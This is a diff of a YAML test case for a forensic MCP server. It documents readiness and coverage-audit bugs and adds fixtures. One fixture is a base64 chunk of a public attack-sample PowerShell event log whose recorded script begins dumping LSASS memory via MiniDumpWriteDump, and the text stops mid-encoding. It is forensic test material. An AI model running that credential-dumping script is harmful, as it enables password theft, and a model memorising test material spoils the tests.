@@ -1,15 +1,23 @@
-# Matrix case P1027-006: only finalize_report checks for batches that have
-# not finished (findings.py:644-662); the shared gate evaluation
+# Matrix case P1027-006, with P1027-002 and P1030-007 gathered into it:
+# remaining work is not counted before readiness or no gaps is reported.
+# Each scene has its own case and its own evidence folder (${EVIDENCE}/c1,
+# c2, c3), so one scene's files are not scanned into another's case.
+# Scene 1 (P1027-006): only finalize_report checks for batches that have not
+# finished (findings.py:644-662); the shared gate evaluation
 # (_evaluate_finalize_gates) has no such gate, so check_finalize_readiness
 # and get_investigation_summary (review.py:399-437) judge readiness without
-# the running batch, and the same moment gets two different answers.
-# Three findings cite the scan_evidence call (its tool_call_id is kept with
-# save), and the narrative and both audits are filled, so every gate of
-# _evaluate_finalize_gates passes while the batch is still running.
-# No disk image is shipped: the image is a 4 MiB sparse placeholder, and the
-# stand-in for The Sleuth Kit 4.11 fls sleeps 300 seconds (a large volume)
-# before printing a listing in `fls -r -p` layout, so the batch is still
-# running at every later call.
+# the running batch. Three findings cite the scan_evidence call (its
+# tool_call_id is kept with save), and the narrative and both audits are
+# filled. The image is a 4 MiB sparse placeholder, and the stand-in for The
+# Sleuth Kit 4.11 fls sleeps 300 seconds (a large volume) before printing a
+# listing in `fls -r -p` layout, so the batch is still running.
+# Scene 2 (P1027-002): gate 4 (audit_tools_called) and remaining_work look
+# only at whether audit_tool_coverage has been called (findings.py:156-173,
+# review.py:399-413); the total_gaps and tools_not_run it returned are not
+# read again.
+# Scene 3 (P1030-007): audit_tool_coverage skips every item whose
+# artifact_type has no entry in _EVIDENCE_TOOL_MAP (review.py:216-219) and
+# says nothing about it; log_file and log_directory have no entry.
 case_id: P1027-006
 problem: P1027
 server: mulder
@@ -19,21 +27,229 @@ display: multi-call
 level: mcp
 realism: possible
 realism_ko: "묶음을 띄운 뒤 기다리지 말고 분석을 이어 가라는 서버 안내를 따르면, 큰 이미지의 `run_fls`가 도는 동안 마감 준비를 묻는 일이 생긴다."
-coverage: full
-summary: >-
-  With run_fls still running in a background batch and three findings, the
-  narrative and both audits in place, get_investigation_summary and
-  check_finalize_readiness both answer ready_to_finalize: true and name no
-  batch, while finalize_report at the same moment is blocked because the
-  batch still has a running job.
-summary_ko: "`run_fls`가 백그라운드 묶음에서 아직 도는 동안 발견사항 3건, 보고서 본문, 두 점검을 채우면 `get_investigation_summary`와 `check_finalize_readiness`는 모두 `ready_to_finalize: true`를 돌려주고 그 묶음을 말하지 않는다. 같은 시점의 `finalize_report`는 묶음에 실행 중인 작업이 있다며 막힌다."
-symptom_ko: "이 서버는 끝나지 않은 묶음 확인을 `finalize_report`에만 두고, 마감 준비 점검과 진척 요약의 판단에는 넣지 않는다."
-expected_ko: "마감 판단을 알려 주는 도구는 모두 같은 남은 작업을 계산에 넣어야 한다."
-impact_ko: "점검 도구와 진척 요약은 마감할 수 있다고 하지만 `finalize_report`는 끝나지 않은 묶음 때문에 막힌다. 마감 준비 판단이 도구마다 달라, 점검 도구만 본 모델은 묶음이 남은 것을 `finalize_report`가 막을 때에야 안다(모델 실행으로 확인한 것은 아니다)."
-setup_ko: "디스크 이미지 자리에 빈 파일을 두고, 300초 걸리는 `fls` 대역으로 `start_extraction_batch([run_fls])`를 시작한다. 사건 만들기 호출을 근거로 든 발견사항 3건, 보고서 본문, 두 점검 도구를 채운 뒤 진척 요약, 마감 점검, 마감을 차례로 부른다."
+coverage: "partial: in the tools-not-run scene, ready_to_finalize: true, which also needs three findings and a narrative, was not run; in the skipped-type scene log_file and log_directory are shown, and browser_history, autoruns_csv and yara_rules, left out of the map the same way, were not run"
+coverage_ko: "미실행 도구 장면에서는 발견사항 3건과 보고서 본문이 더 필요한 `ready_to_finalize: true`까지는 실행하지 않았다. 건너뛴 유형 장면에서는 `log_file`과 `log_directory`만 보였고, 같은 방식으로 맵에서 빠지는 `browser_history`, `autoruns_csv`, `yara_rules`는 실행하지 않았다."
+summary: "Readiness and coverage are reported without counting the work left: with run_fls still running in a background batch, get_investigation_summary and check_finalize_readiness both answer ready_to_finalize: true and name no batch while finalize_report at the same moment is blocked by it; right after audit_tool_coverage reports total_gaps 3 and three tools not run, check_finalize_readiness passes the audit_tools_called gate and remaining_work names none of them; in a case holding only an auth.log and a logs/ folder, audit_tool_coverage returns evidence_items 0 and total_gaps 0 with no word that both items were left out."
+summary_ko: "남은 작업을 계산에 넣지 않고 마감 준비나 빈 곳 없음을 알린다. `run_fls`가 백그라운드 묶음에서 아직 도는 동안 `get_investigation_summary`와 `check_finalize_readiness`는 모두 `ready_to_finalize: true`를 돌려주고 그 묶음을 말하지 않는데, 같은 시점의 `finalize_report`는 그 묶음 때문에 막힌다. `audit_tool_coverage`가 `total_gaps: 3`과 실행하지 않은 도구 3개를 알린 바로 뒤에도 `check_finalize_readiness`는 `audit_tools_called` 관문을 통과로 두고 `remaining_work`에는 그 도구가 없다. `auth.log`와 `logs/` 폴더만 있는 사건에서 `audit_tool_coverage`는 두 항목을 뺐다는 말 없이 `evidence_items: 0`, `total_gaps: 0`을 돌려준다."
+symptom_ko: "이 서버는 끝나지 않은 묶음, 점검이 찾은 미실행 도구, 도구 맵에 없는 증거를 마감 준비 판단과 도구 점검 결과에 넣지 않는다."
+expected_ko: "마감 판단과 점검 결과를 알려 주는 도구는 끝나지 않은 묶음, 점검이 찾은 미실행 도구, 점검하지 못한 증거를 모두 남은 작업으로 계산에 넣어야 한다."
+impact_ko: "진척 요약과 마감 점검은 마감할 수 있다고 하지만 `finalize_report`는 끝나지 않은 묶음 때문에 막혀, 같은 시점에 마감 판단이 도구마다 다르다. 점검이 찾은 미실행 도구는 마감 관문과 남은 작업 목록에 실리지 않는다. 도구 맵에 없는 증거만 있는 사건의 점검 응답은 로그를 하나도 분석하지 않은 상태와 빠진 분석이 없는 상태를 가르지 못한다."
+setup_ko: "장면마다 따로 사건과 증거 폴더를 둔다. 첫 장면은 디스크 이미지 자리에 빈 파일을 두고, 300초 걸리는 `fls` 대역으로 `start_extraction_batch([run_fls])`를 시작한 뒤 발견사항 3건, 보고서 본문, 두 점검 도구를 채운다. 둘째 장면은 PowerShell Operational 로그 하나로 사건을 만들고 분석 도구 없이 두 점검 도구를 부른다. 셋째 장면은 리눅스 서버의 `auth.log`와 nginx `logs/` 폴더만 증거로 둔다."
 fixture:
-  - path: disk/WKS-0142.dd
+  - path: "c1/disk/WKS-0142.dd"
     size: 4194304
+  # Windows PowerShell Operational log from the public EVTX-ATTACK-SAMPLES set
+  # (Powershell_4104_MiniDumpWriteDump_Lsass.evtx, host MSEDGEWIN10), as in
+  # P2054-017: only the first 11,112 bytes are given and `size` pads the
+  # chunk back to its 69,632 bytes.
+  - path: "c2/winevt/Microsoft-Windows-PowerShell%4Operational.evtx"
+    size: 69632
+    base64: |
+      RWxmRmlsZQAAAAAAAAAAAAAAAAAAAAAABQAAAAAAAACAAAAAAQADAAAQAQAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAJ2zfaAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEVsZkNobmsA
+      AQAAAAAAAAAEAAAAAAAAAAEAAAAAAAAABAAAAAAAAACAAAAAGAwAAGgbAADgsULqAAAAAAAAAAAA
+      AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEA
+      AABMheXoAAAAAAAAAAAAAAAAHQYAADgIAADzBQAA6AQAAAAAAAAAAAAAAAAAAAYKAAA9AwAAAAAA
+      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
+      KPQFaj+H6AMAAE0AaQBjAHIAbwBzAG8AZgB0AC0AVwBpAG4AZABvAHcAcwAtAFAAbwB3AGUAcgBT
+      AGgAZQBsAGwAO4XBoEBcFUuHZjzxxY+YWk0AaQBjAHIAbwBzAG8AZgB0AC0AVwBpAG4AZABvAHcA
+      cwAtAFAAbwB3AGUAcgBTAGgAZQBsAGwALwBPAHAAZQByAGEAdABpAG8AbgBhAGwADwEBAAwBBsEL
+      TBEIAAAAAAAABsELTE5jgVSr0yC778sOHS4AAAAPAQEAAf//IgAAADgIAAAAAAAARIIJAEUAdgBl
+      AG4AdABEAGEAdABhAAAAAgQAAAAAAAAAAAAAAAAAAGgGAAAqKgAAOAIAAAIAAAAAAAAAxAT2F+pO
+      1gEPAQEADAGmE6X1JgIAABIAAAABAAQAAQAEAAIABgACAAYAAAAAAAgAFQAIABEAEAAPAAQACAAE
+      AAgACAAKAAEABAAcABMAAAAAADgAAQAQAA8AUAABANMAIQAECm8AANEAAAAAAAAAAMcD6BfqTtYB
+      4+qlSjNPAABQHaZKM0/WAWAbAAB8BwAAyQMAAAAAAAABAQUAAAAAAAUVAAAAksZNzpOjKPQFaj+H
+      6AMAAE0AaQBjAHIAbwBzAG8AZgB0AC0AVwBpAG4AZABvAHcAcwAtAFAAbwB3AGUAcgBTAGgAZQBs
+      AGwAO4XBoEBcFUuHZjzxxY+YWk0AaQBjAHIAbwBzAG8AZgB0AC0AVwBpAG4AZABvAHcAcwAtAFAA
+      bwB3AGUAcgBTAGgAZQBsAGwALwBPAHAAZQByAGEAdABpAG8AbgBhAGwADwEBAAwBu34D89MJAAAA
+      AAAAu34D8/woF16AvyRVbTAm7ngAAAAPAQEAAf//bAAAADgIAAACQf//NQAAAAYKAADOBQAAim8E
+      AEQAYQB0AGEAAAAVAAAABj0DAAAFAQYAcABhAHIAYQBtADEAAg0AAAEEQf//IwAAAAYKAAAVAAAA
+      Bj0DAAAFAQYAcABhAHIAYQBtADIAAg0BAAEEBAACAAAACAABACAAAQA3ADAAMAA4AEQAZQBmAGEA
+      dQBsAHQAQQBwAHAARABvAG0AYQBpAG4AAAAAAAA4AgAAKioAAHgBAAADAAAAAAAAAIKNwR3qTtYB
+      DwEBAAwBphOl9SYCAAASAAAAAQAEAAEABAACAAYAAgAGAAAAAAAIABUACAARABAADwAEAAgABAAI
+      AAgACgABAAQAHAATAAAAAAA4AAEAEAAPAFAAAQATACEABAIEAAKgAAAAAAAAAADEBPYX6k7WAePq
+      pUozTwAAUB2mSjNP1gFgGwAAnBUAAMoDAAAAAAAAAQEFAAAAAAAFFQAAAJLGTc6Toyj0BWo/h+gD
+      AABNAGkAYwByAG8AcwBvAGYAdAAtAFcAaQBuAGQAbwB3AHMALQBQAG8AdwBlAHIAUwBoAGUAbABs
+      ADuFwaBAXBVLh2Y88cWPmFpNAGkAYwByAG8AcwBvAGYAdAAtAFcAaQBuAGQAbwB3AHMALQBQAG8A
+      dwBlAHIAUwBoAGUAbABsAC8ATwBwAGUAcgBhAHQAaQBvAG4AYQBsAA8BAQAMAQbBC0wRCAAAAAAA
+      AAAAAAAAeAEAACoqAABQDwAABAAAAAAAAAAAAAAAAAAAAA8BAQAMAaYTpfUmAgAAEgAAAAEABAAB
+      AAQAAgAGAAIABgAAAAAACAAVAAgAEQAQAA8ABAAIAAQACAAIAAoAAQAEABwAEwAAAAAAOAABABAA
+      DwBQAAEA7Q0hAAMPAgAIEAAAAAAAAAAAgo3BHepO1gHj6qVKM08BADorpkozT9YBYBsAAFgZAADL
+      AwAAAAAAAAEBBQAAAAAABRUAAACSxk3Ok6Mo9AVqP4foAwAATQBpAGMAcgBvAHMAbwBmAHQALQBX
+      AGkAbgBkAG8AdwBzAC0AUABvAHcAZQByAFMAaABlAGwAbAA7hcGgQFwVS4dmPPHFj5haTQBpAGMA
+      cgBvAHMAbwBmAHQALQBXAGkAbgBkAG8AdwBzAC0AUABvAHcAZQByAFMAaABlAGwAbAAvAE8AcABl
+      AHIAYQB0AGkAbwBuAGEAbAAPAQEADAFY6BNPgw0AAAAAAABY6BNPc35iXlXdWuiYG3r5GgEAAA8B
+      AQAB//8OAQAAOAgAAAJB//8xAAAABgoAACMAAAAGPQMAAAUBDQBNAGUAcwBzAGEAZwBlAE4AdQBt
+      AGIAZQByAAINAAAHBEH//y8AAAAGCgAAIQAAAAY9AwAABQEMAE0AZQBzAHMAYQBnAGUAVABvAHQA
+      YQBsAAINAQAHBEH//zUAAAAGCgAAJwAAAAY9AwAABQEPAFMAYwByAGkAcAB0AEIAbABvAGMAawBU
+      AGUAeAB0AAINAgABBEH//zEAAAAGCgAAIwAAAAY9AwAABQENAFMAYwByAGkAcAB0AEIAbABvAGMA
+      awBJAGQAAg0DAAEEQf//HwAAAAYKAAARAAAABj0DAAAFAQQAUABhAHQAaAACDQQAAQQEAAUAAAAE
+      AAcABAAHAAQMAQBIAAEAQAABAAEAAAABAAAAZgB1AG4AYwB0AGkAbwBuACAATQBlAG0AbwByAHkA
+      KAAkAHAAYQB0AGgAKQANAAoAewANAAoACQAJAAkAIAAgAA0ACgAJAAkACQAgACAADQAKAAkACQAk
+      AFAAcgBvAGMAZQBzAHMAIAA9ACAARwBlAHQALQBQAHIAbwBjAGUAcwBzACAAbABzAGEAcwBzAA0A
+      CgAJAAkAJABEAHUAbQBwAEYAaQBsAGUAUABhAHQAaAAgAD0AIAAkAHAAYQB0AGgADQAKAAkACQAN
+      AAoACQAJACQAVwBFAFIAIAA9ACAAWwBQAFMATwBiAGoAZQBjAHQAXQAuAEEAcwBzAGUAbQBiAGwA
+      eQAuAEcAZQB0AFQAeQBwAGUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAu
+      AEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBXAGkAbgBkAG8AdwBzAEUAcgByAG8AcgBSAGUAcABvAHIA
+      dABpAG4AZwAnACkADQAKAAkACQAkAFcARQBSAE4AYQB0AGkAdgBlAE0AZQB0AGgAbwBkAHMAIAA9
+      ACAAJABXAEUAUgAuAEcAZQB0AE4AZQBzAHQAZQBkAFQAeQBwAGUAKAAnAE4AYQB0AGkAdgBlAE0A
+      ZQB0AGgAbwBkAHMAJwAsACAAJwBOAG8AbgBQAHUAYgBsAGkAYwAnACkADQAKAAkACQAkAEYAbABh
+      AGcAcwAgAD0AIABbAFIAZQBmAGwAZQBjAHQAaQBvAG4ALgBCAGkAbgBkAGkAbgBnAEYAbABhAGcA
+      cwBdACAAJwBOAG8AbgBQAHUAYgBsAGkAYwAsACAAUwB0AGEAdABpAGMAJwANAAoACQAJACQATQBp
